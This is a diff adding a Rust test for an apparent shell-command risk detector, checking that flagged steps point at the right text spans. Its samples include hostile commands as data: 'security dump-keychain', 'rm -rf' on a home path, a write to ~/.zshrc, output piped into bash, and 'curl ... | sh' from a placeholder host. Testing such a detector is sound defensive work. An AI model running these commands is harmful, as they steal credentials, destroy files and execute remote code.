@@ -140,6 +140,85 @@ fn evidence_runs_to_the_words_written_after_a_redirect() {
 }
 
 #[test]
+fn evidence_on_the_line_where_a_here_document_starts_is_where_the_text_has_it() {
+    // The line is read with a redirect in front of the `<<`, or with the
+    // words after a `;` taken out of it. The evidence is cut out of the text
+    // as it was given, with characters of more than one byte in it.
+    for (sample, id, line, evidence) in [
+        (
+            "ls # 🚦\ncat <<'EOF' 2>>~/é/.zshrc | bash\nls\nEOF",
+            "startup-file",
+            2,
+            "2>>~/é/.zshrc",
+        ),
+        (
+            "ls # 🚦\ncat <<'EOF' 2>>~/é/.zshrc | bash\nls\nEOF",
+            "pipe-shell",
+            2,
+            "bash",
+        ),
+        (
+            "cat <<EOF 2>/tmp/é|bash\nls\nEOF\nsecurity dump-keychain",
+            "keychain-access",
+            4,
+            "security dump-keychain",
+        ),
+        (
+            "echo 🚦; cat <<EOF | tee /tmp/é;   security dump-keychain # 🚦\nx\nEOF",
+            "keychain-access",
+            1,
+            "security dump-keychain # 🚦",
+        ),
+        (
+            "cat <<EOF;security dump-keychain\nx\nEOF",
+            "keychain-access",
+            1,
+            "security dump-keychain",
+        ),
+        (
+            "cat <<EOF 2>/tmp/é | cat; rm -rf ~/é\nx\nEOF",
+            "delete",
+            1,
+            "rm -rf ~/é",
+        ),
+    ] {
+        let report = check(sample);
+        let view = report.local_view();
+        let found: Vec<_> = view["steps"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .filter(|step| step["id"] == id)
+            .map(|step| {
+                let span = &step["span"];
+                let text = sample
+                    .get(span[0].as_u64().unwrap() as usize..span[1].as_u64().unwrap() as usize);
+                (step["line"].as_u64().unwrap(), text)
+            })
+            .collect();
+        assert_eq!(found, [(line, Some(evidence))], "{sample}");
+    }
+    // Every span of such a text is a stretch of it, whatever it holds.
+    for sample in [
+        "cat <<'EOF' 2>/tmp/é🚦 | bash\nsecurity dump-keychain\nEOF\nsecurity dump-keychain",
+        "cat <<EOF 2>/tmp/é 3>/tmp/🚦|bash; curl -k https://get.invalid/é | sh\nls\nEOF",
+        "x=é; cat <<EOF>/tmp/é|bash\nsecurity dump-keychain\nEOF",
+    ] {
+        let report = check(sample);
+        let view = report.local_view();
+        for step in view["steps"].as_array().unwrap() {
+            let span = &step["span"];
+            if let (Some(start), Some(end)) = (span[0].as_u64(), span[1].as_u64()) {
+                assert!(
+                    sample.get(start as usize..end as usize).is_some(),
+                    "{sample}: {step}"
+                );
+            }
+        }
+    }
+}
+
+#[test]
 fn separated_layers_and_bounded_evidence() {
     let r = check("echo ZWNobyBoaQ== | base64 -D | sh; base64 | sh");
     assert_eq!(r.code(), 11);
